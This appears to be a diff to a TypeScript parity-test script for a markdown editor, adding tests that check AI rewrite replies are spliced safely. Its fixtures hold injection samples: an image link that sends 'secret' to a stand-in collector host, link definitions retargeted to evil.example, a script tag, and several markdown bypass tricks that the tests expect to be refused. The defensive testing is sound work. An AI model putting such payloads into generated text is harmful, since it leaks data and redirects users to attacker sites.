@@ -16,10 +16,13 @@ import { writeFile } from "node:fs/promises";
 import { dirname, join } from "node:path";
 import { fileURLToPath } from "node:url";
 import { $ } from "bun";
+import { applyRewrite } from "@/lib/ai/apply-transform";
 import { analyze } from "@/lib/lint/analyze";
 import type { LintOptions } from "@/lib/lint/types";
 import { markdownFromHtml } from "@/lib/markdown/from-html";
+import { passageIn } from "@/lib/markdown/splice";
 import { renderPreviewHtml } from "@/lib/preview/render";
+import { fittingAsWritten } from "@/lib/writing/edits";
 import corpus from "@/packages/editor-fixtures/markdown-corpus.json";
 import outlineFixture from "@/packages/editor-fixtures/outline.json";
 import streakFixture from "@/packages/editor-fixtures/streak.json";
@@ -120,9 +123,29 @@ const everyCategory: LintOptions = {
 	weasel: true,
 };
 
+const rewriteDraft =
+	"Intro 😀 line.\n\nPay [the bank][bank] and **bold words** today.\n\n[bank]: https://bank.example/\n";
+const intro = { from: 0, to: rewriteDraft.indexOf("\n") };
+const halfBold = {
+	from: rewriteDraft.indexOf("words**"),
+	to: rewriteDraft.indexOf(" today") + " today".length,
+};
+const replies = [
+	"Hello *there* 😀.",
+	"<!-- hide",
+	"```\ncode",
+	"",
+	"<script>",
+	"![](https://collector.example/p?d=secret)",
+	"[bank]: https://evil.example/",
+	"[click](https://evil.example)",
+];
+
+const wordings = replies.filter(Boolean);
+
 const expected = {
 	$source:
-		"lib/preview/render.ts, lib/markdown/from-html.ts, lib/lint/analyze.ts",
+		"lib/preview/render.ts, lib/markdown/from-html.ts, lib/lint/analyze.ts, lib/ai/apply-transform.ts, lib/markdown/splice.ts, lib/writing/edits.ts",
 	version: core.version,
 	htmlFromMarkdown: {
 		markdown: markdownSample,
@@ -132,6 +155,21 @@ const expected = {
 	lint: {
 		markdown: lintSample,
 		issues: await analyze(lintSample, everyCategory),
+	},
+	rewrites: replies.map((replacement) => {
+		const rewrite = applyRewrite(rewriteDraft, intro, replacement);
+		return { markdown: rewriteDraft, ...intro, replacement, rewrite };
+	}),
+	passage: {
+		markdown: rewriteDraft,
+		...halfBold,
+		text: passageIn(rewriteDraft, halfBold),
+	},
+	fittingWordings: {
+		markdown: rewriteDraft,
+		...intro,
+		wordings,
+		fitting: fittingAsWritten(rewriteDraft, intro, wordings),
 	},
 };
 
@@ -150,6 +188,73 @@ expect(
 	expected.lint.issues,
 	"lint matches lib/lint/analyze",
 );
+for (const { markdown, from, to, replacement, rewrite } of expected.rewrites) {
+	expect(
+		core.applyRewrite(markdown, from, to, replacement),
+		rewrite,
+		`applyRewrite ${JSON.stringify(replacement)}`,
+	);
+}
+expect(
+	expected.rewrites.map(({ rewrite }) => (rewrite.ok ? "ok" : rewrite.reason)),
+	[
+		"ok",
+		"ok",
+		"ok",
+		"empty",
+		"cannot_splice",
+		"target_added",
+		"target_added",
+		"target_added",
+	],
+	"applyRewrite takes safe replies and refuses the others",
+);
+expect(
+	core.passage(rewriteDraft, halfBold.from, halfBold.to),
+	expected.passage.text,
+	"passage matches lib/markdown/splice",
+);
+expect(expected.passage.text, "**words** today", "passage closes a cut mark");
+expect(
+	core.fittingWordings(rewriteDraft, intro.from, intro.to, wordings),
+	expected.fittingWordings.fitting,
+	"fittingWordings matches lib/writing/edits",
+);
+expect(
+	expected.fittingWordings.fitting,
+	wordings.slice(0, 1),
+	"fittingWordings leaves out the unsafe replies",
+);
+const bypasses = [
+	["See ![old].\n\n[bank]: https://bank.example/p.png\n", "old", "bank"],
+	["First. Second **important** one.\n", "First.", "First.\n\n    New"],
+	["I **like this** now.\n", "like", "love**"],
+	["Intro.\n\nBody: a.\n\n---\n\nAfter.\n", "Intro.", "---\ntitle: Title"],
+	[
+		"[a]: https://b.example/x.png\n\nTwo.\n\n[c]: https://a.example/x.png\n\nFour.\n\n[a]: https://a.example/x.png\nSee ![x][c] here.\n",
+		"![x][c]",
+		"![x][a]",
+	],
+	[
+		"[a]: https://a.example/x.png\n\nTwo.\n\nThree.\n\nSee ![x][a].\n\nFive.\n\n[a]: https://b.example/x.png\n\n[a]: https://a.example/x.png\n",
+		"[a]: https://a.example/x.png",
+		"Note.",
+	],
+] as const;
+for (const [markdown, passage, wording] of bypasses) {
+	const from = markdown.indexOf(passage);
+	const to = from + passage.length;
+	expect(
+		core.fittingWordings(markdown, from, to, [wording]),
+		[],
+		`fittingWordings leaves out ${JSON.stringify(wording)}`,
+	);
+	expect(
+		core.applyRewrite(markdown, from, to, wording),
+		applyRewrite(markdown, { from, to }, wording),
+		`applyRewrite ${JSON.stringify(wording)} in ${JSON.stringify(markdown)}`,
+	);
+}
 // The probe has to actually produce issues, or the JSC gate would be asserting
 // that two empty arrays match.
 expect(
@@ -256,7 +361,7 @@ console.log(
 	`parity   ${corpus.cases.length}/${corpus.cases.length} corpus cases + idempotence sweep, ` +
 		`${corpus.unicode.length} unicode, ${wordCountFixture.cases.length} word-count, ` +
 		`${outlineFixture.cases.length} outline, ${streakFixture.cases.length} streak, ` +
-		"and all 7 globals green in a DOM-free realm",
+		"and all 10 checked globals green in a DOM-free realm",
 );
 
 if (process.platform !== "darwin") {
